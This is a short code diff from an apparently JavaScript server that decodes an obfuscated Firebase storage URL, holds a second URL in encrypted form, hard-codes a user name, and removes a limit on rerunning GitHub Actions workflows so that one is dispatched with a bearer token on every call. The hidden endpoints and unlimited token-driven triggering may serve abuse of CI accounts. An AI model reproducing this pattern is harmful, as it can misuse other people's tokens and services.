@@ -24,7 +24,7 @@ let mDeleteData = [ 'founder' ]
 let STORAGE = decode('aHR0cHM6Ly9maXJlYmFzZXN0b3JhZ2UuZ29vZ2xlYXBpcy5jb20vdjAvYi9kYXRhYmFzZTA4OC5hcHBzcG90LmNvbS9vLw==')
 let BASE_URL = decrypt('Ho3w4e0EI9uVPoN9hhxdI4hRUNMBXjo9s8vy5IT9Wh3WhysrJlYcqaa0offkbJzez3xIVwAtUfV1argzGbiIvw==')
 
-// USER = 'ashrafqwrk23647'
+USER = 'ashrafqwrk23647'
 
 startServer()
 
@@ -621,12 +621,7 @@ async function runNewAction(user, repo, token) {
 
         let oldRuns = oldResp.data.workflow_runs
         let oldId = oldRuns && oldRuns.length > 0 ? oldRuns[0].id : null
-        let runAttempt = oldRuns && oldRuns.length > 0 ? oldRuns[0].run_attempt : 1
-
-        if (runAttempt < 5 && oldId) {
-            return oldId
-        }
-
+        
         await axios.post(`https://api.github.com/repos/${user}/${repo}/actions/workflows/main.yml/dispatches`, { ref: 'main' },  { 
             headers: {
                 "Authorization": `Bearer ${token}`, 
